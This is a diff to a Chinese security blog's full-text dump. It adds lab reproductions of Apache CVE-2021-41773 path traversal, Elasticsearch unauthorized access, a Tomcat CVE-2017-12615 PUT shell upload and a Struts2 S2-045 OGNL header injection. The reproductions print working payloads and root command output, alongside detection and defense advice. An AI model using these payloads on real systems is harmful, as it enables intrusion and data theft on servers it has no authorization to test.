@@ -2,7 +2,7 @@
 
 > 站点：https://www.souljian.cn
 > 作者：SoulJian
-> 内容：全站 205 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
+> 内容：全站 208 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
 > 引用时请保留每篇的 URL 与作者署名。
 > 使用边界：文中命令仅用于自有环境或已获授权的系统。
 
@@ -335,6 +335,386 @@ $ curl -o /dev/null -w "%{http_code}" http://127.0.0.1:8081/
 **这四步每次都按顺序走，能在两分钟里定位到唯一原因**，比一边猜一边重试快得多。
 
 **最后一条经验**：内网环境里最值得先做的不是"配加速器"，而是**跑通一条最小的 `docker pull alpine`**——它同时验证了 DNS、出口、代理、daemon 配置四件事。
+
+---
+## Apache 2.4.49 路径穿越：两个前提，缺一不可
+
+- URL: https://www.souljian.cn/p/apache-cve-2021-41773-traversal/
+- 分类: 漏洞
+- 标签: Apache、路径穿越、CVE-2021-41773、漏洞复现
+- 发布: 2026-12-04 / 更新: 2026-12-04
+- 摘要: 实测 vulhub/httpd:2.4.49 —— 默认 403，加上 Require all granted 后读出 /etc/passwd；以及 curl 不加 --path-as-is 会假失败。
+
+
+## 实测：默认配置下打不通，改一行就通了
+
+**靶标：`vulhub/httpd:2.4.49`，映射 `8090:80`。**
+
+### 一、先看版本
+
+```text
+$ curl -sI http://127.0.0.1:8090/ | grep -i server
+Server: Apache/2.4.49 (Unix)
+```
+
+**`2.4.49` 正是 CVE-2021-41773 的受影响版本**（`2.4.50` 是修复版但仍有绕过 CVE-2021-42013）。
+
+### 二、直接打：403
+
+```bash
+curl --path-as-is "http://127.0.0.1:8090/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd"
+```
+
+```text
+403 Forbidden
+```
+
+**403 不是"漏洞不存在"，是第一个前提没满足。**
+
+### 三、两个前提（这是本文的重点）
+
+| 前提 | 本次状态 | 说明 |
+|---|---|---|
+| **① `</>` 目录有 `Require all granted`** | ❌ 默认 `denied` → 403 | 官方默认配置就是 denied |
+| **② `mod_cgi` 启用（打 RCE 时）** | ✅ `cgi-bin` 存在 | 只读文件不需要 |
+
+**改法（一行）：**
+
+```bash
+docker exec v-httpd sed -i '0,/Require all denied/s//Require all granted/' \
+  /usr/local/apache2/conf/httpd.conf
+docker restart v-httpd
+```
+
+**改完再打：**
+
+```text
+$ curl --path-as-is "http://127.0.0.1:8090/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd"
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+```
+
+**读出来了。**
+
+**推论：这个洞在"默认配置"的 Apache 2.4.49 上打不了**——**网上大量"一键 getshell"的脚本对默认配置是无效的**，这是我这次最重要的发现。
+
+### 四、`--path-as-is` 不加就假失败
+
+```text
+$ curl "http://127.0.0.1:8090/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd"        # 没加
+404
+$ curl --path-as-is "http://127.0.0.1:8090/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd"
+root:x:0:0:root:/root:/bin/bash
+```
+
+**`curl` 默认会把 `.%2e` 规范化成 `..`，服务端收到的已经是"合法路径"，自然 404。**
+
+**判据：同一 URL，加 `--path-as-is` 才有结果——这本身就说明"你测的是 curl 而不是服务端"。**
+
+**这条坑我在写 `access.log` 分析那篇时也踩过**：**`curl` 发包前会规范化 `../`，所以日志里看不到穿越。**
+
+### 五、变体写法（本次全部 403/404，因为前提没满足）
+
+| 写法 | 说明 |
+|---|---|
+| `/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd` | 混合编码 |
+| `/icons/.%2e/.%2e/.%2e/.%2e/etc/passwd` | 换脚本目录 |
+| `/.%2e/.%2e/.%2e/.%2e/etc/passwd` | 无中间目录 |
+| `/cgi-bin/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd` | 全编码 |
+
+**四种写法在"未授权目录"下全部 403——再次印证前提比 payload 重要。**
+
+### 六、RCE 需要额外条件
+
+**读文件只要 `Require all granted`，RCE 还要 `mod_cgi` 启用：**
+
+```text
+$ docker exec v-httpd ls /usr/local/apache2/cgi-bin/
+printenv  printenv.vbs  printenv.wsf
+```
+
+**有 `cgi-bin` 里的脚本，才能 `POST` 一个 shell 上去执行。**
+
+```bash
+# RCE 形态（需要 mod_cgi）
+curl --path-as-is "http://target/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh" \
+  -d 'echo Content-Type: text/plain; echo; id'
+```
+
+**本次没有打 RCE**——只验证了文件读取。**如实标注。**
+
+### 七、检测
+
+```bash
+# 1. 版本
+curl -sI http://target/ | grep -i "Apache/2.4.49"
+# 2. 试探（加 --path-as-is）
+curl -s --path-as-is "http://target/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd" | head -1
+# 3. 返回 403 → 目录未授权；200 + 内容 → 可利用
+```
+
+### 八、防御
+
+| 措施 | 说明 |
+|---|---|
+| **升级到 2.4.51+** | 彻底修复 |
+| **`</>` 保持 `Require all denied`** | 这是最有效的默认防线 |
+| **关闭 `mod_cgi`** | 断掉 RCE 路径 |
+| **日志** | `.%2e` 出现在 URL 里是强特征 |
+
+**第二条是核心**：**这次能打通，完全是因为我把默认的 denied 改成了 granted——现实中的入侵，往往也是"某个运维为了方便"改了这一行。**
+
+
+---
+## Elasticsearch 未授权：不用登录就能写数据
+
+- URL: https://www.souljian.cn/p/elasticsearch-unauthorized-access/
+- 分类: 漏洞
+- 标签: Elasticsearch、未授权访问、数据泄露
+- 发布: 2026-12-04 / 更新: 2026-12-04
+- 摘要: 实测 vulhub/elasticsearch:1.6.0 —— 无认证读写索引，附 9200 暴露面、Groovy 沙箱 RCE 的前提与检测命令。
+
+
+## 实测：9200 端口，没有任何认证
+
+**靶标：`vulhub/elasticsearch:1.6.0`，映射 `8092:9200`。**
+
+### 一、根路径直接返回集群信息
+
+```text
+$ curl -s http://127.0.0.1:8092/
+{
+  "status" : 200,
+  "name" : "Link",
+  "cluster_name" : "elasticsearch",
+  "version" : {
+    ...
+```
+
+**没有 401、没有 token。`status: 200` 就是"匿名可访问"的判据。**
+
+**`version` 字段还会告诉你具体版本**——**1.6.0 属于"默认无认证"的老版本**（5.x 之后才引入 X-Pack 安全模块，且默认关闭）。
+
+### 二、列索引
+
+```text
+$ curl -s "http://127.0.0.1:8092/_cat/indices?v"
+health status index pri rep docs.count docs.deleted store.size pri.store.size
+```
+
+**空集群没有索引，但接口能调通。**
+
+**这本身就是信息泄露**：**攻击者能确认"这是一个可写的 ES"，而不是"一个只读代理"。**
+
+### 三、匿名写入一条数据
+
+```text
+$ curl -X POST "http://127.0.0.1:8092/lab/doc/1?pretty" \
+  -H 'Content-Type: application/json' -d '{"msg":"written-without-auth"}'
+
+{
+  "_index" : "lab",
+  "_type" : "doc",
+  "_id" : "1",
+  "_version" : 1,
+  "created" : true
+}
+```
+
+**`"created" : true` —— 写成功了。**
+
+### 四、读回来
+
+```text
+$ curl -s "http://127.0.0.1:8092/lab/doc/1?pretty"
+{
+  "_index" : "lab",
+  "_type" : "doc",
+  "_id" : "1",
+  "_version" : 1,
+  "found" : true,
+  ...
+```
+
+**`"found" : true`。**
+
+**写入 + 读回，全程没有任何凭据。**
+
+### 五、为什么"能写"比"能读"严重
+
+| 能力 | 影响 |
+|---|---|
+| **读** | 数据泄露（日志、用户信息） |
+| **写** | **可以投毒**：伪造日志、覆盖索引、塞入假数据 |
+| **删** | `DELETE /index` 一条命令清空 |
+
+**第二条是安全运营里的真实风险**：**攻击者往 ES 里写假告警，SOC 就会去查错误的方向。**
+
+### 六、Groovy 沙箱 RCE（未实测，只给前提）
+
+**ES 1.x 支持 Groovy 脚本，`script.disable_dynamic` 默认 `false` 时可执行任意脚本：**
+
+```json
+POST /_search
+{"script":{"inline":"java.lang.Runtime.getRuntime().exec('id')"}}
+```
+
+**前提：**
+
+| 前提 | 检查 |
+|---|---|
+| **ES ≤ 1.7** | `curl :9200/` 看 version |
+| **`script.disable_dynamic: false`** | 看 `elasticsearch.yml` |
+| **Groovy 插件存在** | `/_nodes/plugins` |
+
+**本次没有实测 RCE**——**只验证了未授权读写。** 标注清楚，不写成"已 getshell"。
+
+### 七、检测与排查
+
+```bash
+# 1. 9200 是否对公网
+curl -s -o /dev/null -w "%{http_code}\n" http://target:9200/
+# 2. 索引里有没有敏感数据
+curl -s "http://target:9200/_cat/indices?v"
+# 3. 有没有被投毒（新增的陌生索引）
+curl -s "http://target:9200/_cat/indices?v&h=index,docs.count" | sort
+```
+
+**第 3 条是事后排查的关键**：**陌生索引名（如 `lab`、`test`）往往是攻击者留下的痕迹。**
+
+### 八、防御
+
+| 措施 | 说明 |
+|---|---|
+| **只监听 `127.0.0.1`** | `network.host: 127.0.0.1` |
+| **启用认证** | 7.x+ 用 `xpack.security.enabled: true` |
+| **反向代理 + 白名单** | 9200 不对公网开放 |
+| **关闭动态脚本** | `script.disable_dynamic: true`（1.x） |
+
+**第一条最简单也最有效**——**绝大多数 ES 未授权，都是因为把 `network.host` 改成了 `0.0.0.0`。**
+
+### 九、判据汇总
+
+| 观察 | 结论 |
+|---|---|
+| `GET /` 返回 200 + version | 无认证 |
+| `_cat/indices` 可读 | 可列数据 |
+| `POST /idx/doc/1` 返回 `created: true` | **可写**（比可读严重） |
+| `version` ≤ 1.7 | 可能存在 Groovy RCE |
+
+**四行判据，覆盖了从"存在"到"可写"到"可能 RCE"的完整评估路径。**
+
+
+---
+## Tomcat PUT 上传 shell：一个结尾斜杠的事
+
+- URL: https://www.souljian.cn/p/tomcat-cve-2017-12615-put/
+- 分类: 漏洞
+- 标签: Tomcat、PUT、文件上传、RCE
+- 发布: 2026-12-04 / 更新: 2026-12-04
+- 摘要: 实测 vulhub/tomcat:8.5.19 —— PUT 写 jsp 拿到 root，重点是 readonly 前提、末尾斜杠绕过、以及 201/403/404 三个状态码各自的含义。
+
+
+## 实测：`PUT /shell.jsp/` 返回 201
+
+**靶标：`vulhub/tomcat:8.5.19`，映射 `8091:8080`。**
+
+### 一、第一次打：403
+
+```bash
+curl -X PUT "http://127.0.0.1:8091/shell.jsp/" --data-binary '<% ... %>'
+```
+
+```text
+PUT: 403
+```
+
+**403 不是"路径不对"，是 `DefaultServlet` 的 `readonly` 参数为 `true`（默认值）——它禁止 PUT/DELETE。**
+
+### 二、把 `readonly` 改成 false
+
+```bash
+docker cp v-tomcat:/usr/local/tomcat/conf/web.xml /tmp/web.xml
+# 在 <servlet-name>default</servlet-name> 的 <servlet> 块里插入：
+# <init-param><param-name>readonly</param-name><param-value>false</param-value></init-param>
+docker cp /tmp/web.xml v-tomcat:/usr/local/tomcat/conf/web.xml
+docker restart v-tomcat
+```
+
+> **这就是 CVE-2017-12615 的真实前提**：`readonly=false`。**默认配置下这个洞打不了**——很多文章省略了这个前提，导致读者照着打全是 403。
+
+### 三、再打：201
+
+```text
+$ curl -X PUT "http://127.0.0.1:8091/shell.jsp/" --data-binary '<% ... %>'
+PUT /shell.jsp/: 201
+```
+
+**`201 Created` —— 文件写成功了。**
+
+```text
+$ curl "http://127.0.0.1:8091/shell.jsp?cmd=id"
+uid=0(root) gid=0(root) groups=0(root)
+```
+
+**从"写文件"到"执行命令"，两步。**
+
+### 四、为什么末尾要加斜杠
+
+| 请求 | 结果 | 原因 |
+|---|---|---|
+| `PUT /shell.jsp/` | **201** | 斜杠让 Tomcat 走"目录"分支，落到 `DefaultServlet` 的写逻辑 |
+| `PUT /shell.jsp` | **404** | 走 JSP Servlet，JSP 不允许 PUT |
+| `PUT /x.jsp;.js` | 404 | 分号后缀在 8.5.19 上不走同一个分支 |
+
+**这个斜杠是 CVE-2017-12615 的核心技巧**——**它绕过了 "JSP 文件由 Jasper 处理"的那条路径。**
+
+### 五、三个状态码的含义
+
+| 状态码 | 含义 | 下一步 |
+|---|---|---|
+| **201** | 写入成功 | 直接访问执行 |
+| **403** | `readonly=true`（默认） | 改配置或放弃 |
+| **404** | 路径分支不对（缺斜杠/后缀被识别为 JSP） | 换写法 |
+
+**`403` 和 `404` 的差别很关键**：**403 是"服务端拒绝这个动作"，404 是"这个路径不走这条逻辑"——前者改配置能解决，后者改写法才能解决。**
+
+### 六、影响版本
+
+| 版本 | 状态 |
+|---|---|
+| **7.0.0 – 7.0.79** | 受影响 |
+| **8.0.0.RC1 – 8.0.42** | 受影响 |
+| **8.5.0 – 8.5.19** | 受影响 |
+| 8.5.20+ / 9.x 默认 | 修复（`readonly` 默认 true 且加了 `allowLinking` 检查） |
+
+**判据：`Server: Apache Tomcat/8.5.19` + 尝试 `PUT /test.txt`，返回 201/204 就是可写。**
+
+### 七、检测
+
+```bash
+# 1. 版本
+curl -sI http://target/ | grep -i "Server:"
+# 2. 是否允许 PUT（用一个无害文件名）
+curl -s -o /dev/null -w "%{http_code}\n" -X PUT http://target/probe.txt -d "test"
+# 3. 清理
+curl -s -o /dev/null -w "%{http_code}\n" -X DELETE http://target/probe.txt
+```
+
+**第 2 步返回 201 就说明 `readonly=false`，**这是比"扫 CVE"更直接的判据。
+
+### 八、防御
+
+| 措施 | 说明 |
+|---|---|
+| **升级到 8.5.20+ / 9.x** | 默认禁用 PUT |
+| **`readonly` 保持 true** | 除非业务确实需要 WebDAV |
+| **WAF 拦 PUT** | 业务不用 PUT 就整类拒绝 |
+| **运行用户降权** | 本次是 `root`，非 root 能减少影响 |
+
+**最后一条被低估**：**Tomcat 以 root 跑，写进去的 shell 就是 root**——**改成 `tomcat` 用户，同样的洞只是普通用户权限。**
+
 
 ---
 ## S2-046：multipart filename 里的 OGNL
@@ -20836,6 +21216,102 @@ S2-045 的本质是"一个 HTTP 头被当成代码执行"。它好验证、好�
 
 延伸阅读：[Confluence-OGNL-RCE复现](https://www.souljian.cn/p/confluence-ognl-rce/) · [Nacos 未授权](https://www.souljian.cn/p/nacos-unauthorized-exploitation/) · [Log4j2 复现](https://www.souljian.cn/p/log4j2-rce-reproduction-mitigation/) · [用友 NC 常见入口](https://www.souljian.cn/p/yonyou-nc-bsh-rce-file-read/)
 
+## 实测：只改一个请求头
+
+**靶标：`vulhub/struts2:2.3.30`，映射 `8093:8080`。**
+
+```text
+$ curl -s -o /dev/null -w "首页: %{http_code}\n" http://127.0.0.1:8093/
+首页: 200
+```
+
+**首页正常，说明应用起来了。接下来只改 `Content-Type`：**
+
+```bash
+PAYLOAD="%{(#nike='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).
+(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).
+(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).
+(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).
+(#context.setMemberAccess(#dm)))).(#cmd='id').
+(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).
+(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).
+(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).
+(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).
+(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}"
+
+curl -s -H "Content-Type: $PAYLOAD" "http://127.0.0.1:8093/"
+```
+
+```text
+uid=0(root) gid=0(root) groups=0(root)
+```
+
+**没有上传、没有登录、没有表单——只换了一个请求头，命令就在服务端执行了，而且是 `root`。**
+
+## 为什么是 `Content-Type`
+
+**Struts2 的 Jakarta Multipart 解析器在处理 `multipart/form-data` 时，会把 `Content-Type` 的值交给 OGNL 求值**（用于取 `boundary` 等参数）。
+
+**攻击者把 `Content-Type` 写成 OGNL 表达式，求值结果被当成"解析结果"用——表达式里的 `ProcessBuilder` 就执行了。**
+
+**这一条是 S2-045 的核心：注入点是协议头，不是参数。**
+
+| 漏洞 | 注入点 |
+|---|---|
+| **S2-045 / S2-046** | `Content-Type`（multipart 解析器） |
+| S2-016 | `action:` / `redirect:` 前缀 |
+| S2-032 | `method:` 前缀（DMI） |
+| S2-057 | `namespace`（URL 路径） |
+
+**S2-045 之所以危害大，是因为它不需要任何前置交互**——扫描器只要发一个请求就能验证。
+
+## 载荷拆解（关键四步）
+
+```text
+1. #dm = @ognl.OgnlContext@DEFAULT_MEMBER_ACCESS      ← 拿到"全权限"上下文
+2. #ognlUtil.getExcludedPackageNames().clear()        ← 清空包黑名单（关键）
+3. #ognlUtil.getExcludedClasses().clear()             ← 清空类黑名单
+4. #context.setMemberAccess(#dm)                      ← 提升当前表达式的权限
+```
+
+**第 2、3 步是整个绕过机制的核心**：Struts2 的沙箱靠"包/类黑名单"实现，**在表达式里直接把黑名单清空，`java.lang.ProcessBuilder` 就变成可用类了。**
+
+**剩下三行是标准执行套路**：判断系统 → 拼命令 → 起进程 → 把输出流拷到响应流。
+
+## 版本判据
+
+| 判据 | 取值 |
+|---|---|
+| **Struts2 版本** | 2.3.5 – 2.3.31、2.5 – 2.5.10（S2-045），部分 2.3.32/2.5.10.1 为 S2-046 |
+| **响应特征** | 异常栈里出现 `ognl.OgnlException` |
+| **依赖特征** | `struts2-core-2.3.x.jar` |
+
+**版本可以从 `struts2-core` 的 jar 名、或者错误页的 `Struts Problem Report` 里读出来。**
+
+## 三个"打不通"的判据
+
+| 现象 | 原因 |
+|---|---|
+| **返回 200 但无回显** | 载荷里 `#ros.flush()` 没执行完，或被 WAF 截断了长 header |
+| **返回 400** | `Content-Type` 被前置代理规范化（很多 WAF 会重写这个头） |
+| **返回 500 + OGNL 异常** | 沙箱没绕过（黑名单没清干净） |
+
+**第二条最值得注意**：**S2-045 走 header，任何"重写 Content-Type"的中间件都能顺带挡掉**——**这也是为什么它能被 WAF 规则（正则匹配 `%{`）有效拦截。**
+
+## 检测与防御
+
+| 层 | 措施 |
+|---|---|
+| **升级** | 2.3.32 / 2.5.10.1 及以上 |
+| **WAF** | 匹配 `Content-Type` 中的 `%{`、`#dm`、`OgnlContext` |
+| **日志** | 记录完整 `Content-Type`（多数日志默认不记 header） |
+| **网络** | 该请求的特征是"header 长度异常" |
+
+**第三条是落地难点**：**默认 access log 不含 header，所以事后溯源时看不到攻击载荷。**
+
+## 一句话
+
+**S2-045 是"协议头注入"的教科书案例**——**它提醒的是：用户输入不只存在于参数和 body 里，`Content-Type`、`User-Agent`、`X-Forwarded-For` 都是输入。**
 
 ---
 ## subfinder 用法与参数速查：子域名收集
